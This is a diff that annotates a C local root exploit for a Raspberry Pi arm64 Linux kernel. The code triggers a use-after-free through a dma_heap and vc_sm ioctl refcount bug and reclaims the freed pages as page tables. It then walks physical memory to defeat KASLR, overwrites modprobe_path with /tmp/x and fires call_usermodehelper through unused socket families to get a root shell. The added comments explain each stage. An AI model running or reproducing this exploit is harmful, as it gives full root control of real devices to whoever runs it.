@@ -22,6 +22,8 @@
 #define OFF_MODPROBE 0x16b12d0ULL
 #define PAIR_OFF     0xEE0000ULL
 
+/* arm64 Image offsets for 6.18.60+rpt-rpi-v8 */
+
 struct ls_params {
     uint32_t enabled, grid_cell_size, grid_width, grid_stride, grid_height;
     int32_t dmabuf;
@@ -76,6 +78,9 @@ int main(void)
     int heap = open("/dev/dma_heap/system", O_RDWR);
     if (vid < 0 || heap < 0) { perror("open"); return 1; }
 
+    /* system heap pages are non-contiguous so the vc_sm import always
+       fails; map_ls_table() puts on the error path and the caller puts
+       again, one ref gone per ioctl */
     static uint8_t *win[NBUF];
     static int dmfd[NBUF];
     for (int i = 0; i < NBUF; i++) {
@@ -92,12 +97,19 @@ int main(void)
     for (int i = 0; i < NBUF; i++)
         for (int r = 0; r < 2; r++)
             s_ctrl_ls(vid, dmfd[i]);
+    /* f_count starts at 2 (fd + vm_file), two ioctls bring it to 0 and
+       __fput frees the pages while we still map them; the heap mmap is
+       remap_pfn_range so it never took refs */
     printf("[*] %d pages freed\n", NBUF * PAGES_PER_BUF);
 
+    /* fault in one page per 2MB block so pte_alloc_one pulls the freed
+       pages back as l3 tables */
     mprotect(big, 128UL << 20, PROT_READ | PROT_WRITE);
     for (int i = 0; i < 64; i++)
         *(volatile uint64_t *)(big + i * (2UL << 20) + 4096ULL * 5) = 0xABCD0000ULL + i;
 
+    /* find which window page is now a pte table: an entry with user+rw
+       bits that maps one of the markers above */
     volatile uint64_t *pt = NULL;
     int ctrl_jslot = -1;
     uint64_t blkbase = 0;
@@ -115,6 +127,10 @@ int main(void)
                     if (process_vm_readv(getpid(), &l, 1, &r, 1, 0) != 8) continue;
                     if ((v & 0xffffffffffff0000ULL) == 0xABCD0000ULL &&
                         (v & 0xffff) == (uint64_t)bi) {
+                        /* clone the entry into an empty slot and read
+                           through it; the marker coming back the same
+                           way proves this page backs that block and
+                           isn't a stale copy */
                         int q2 = -1;
                         for (int u = 0; u < 512; u++)
                             if (u != k && t[u] == 0) { q2 = u; break; }
@@ -138,6 +154,11 @@ int main(void)
     uint64_t pfn0 = (E >> 12) & 0x7fffffffULL;
     printf("[*] pte control, PFN %#llx\n", (unsigned long long)pfn0);
 
+    /* walk physical memory by rewriting the pfn field. one fresh slot
+       per step so the tlb never serves the old translation; when slots
+       run out, mprotect for a range flush. below 0x100 is firmware
+       junk, 0xfc000000 up is bcm2711 mmio and reading a forged entry
+       there is an SError */
     int used[512];
     memset(used, 0, sizeof used);
     used[ctrl_jslot] = 1;
@@ -178,6 +199,9 @@ int main(void)
         if (sigsetjmp(jmp_env, 1) == 0) {
             uint64_t v = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * z);
             reads++;
+            /* Image+0xee0000 holds two relocated pointers 0x10 apart,
+               low one ends in 532e0. kaslr-free anchor for the kernel
+               physical base */
             if ((v >> 40) == 0xffffffULL && (v & 0x1fffffULL) == 0x532e0ULL) {
                 uint64_t v2 = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * z + 8);
                 if (v2 - v == 0x10ULL) {
@@ -196,6 +220,7 @@ int main(void)
                             mv = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * vz + mp_o);
                         in_probe = 0;
                         pt[vz] = 0;
+                        /* has to still read /sbin/mo before we write */
                         if (mv == 0x6f6d2f6e6962732fULL) {
                             in_probe = 0;
                             kbase = cand;
@@ -230,6 +255,8 @@ int main(void)
     volatile char *mp = (volatile char *)(uintptr_t)(blkbase + 4096ULL * z + (mp_phys & 0xfff));
     mp[0]='/'; mp[1]='t'; mp[2]='m'; mp[3]='p'; mp[4]='/'; mp[5]='x'; mp[6]=0; mp[7]=0;
 
+    /* usermodehelper runs /tmp/x as root; the mv makes it fire once so
+       the triggers don't stack shells on the tty */
     char tty[64] = {0};
     if (ttyname_r(0, tty, sizeof tty - 1))
         snprintf(tty, sizeof tty, "/dev/tty");
@@ -241,6 +268,7 @@ int main(void)
     system(cmd);
     printf("[*] modprobe_path phys %#llx\n", (unsigned long long)mp_phys);
 
+    /* unused families -> request_module -> call_usermodehelper */
     int fams[] = {4, 5, 9, 11, 12, 13, 16, 23, 32, 35};
     for (unsigned f = 0; f < sizeof fams / sizeof fams[0]; f++) {
         int sf = socket(fams[f], SOCK_STREAM, 0);
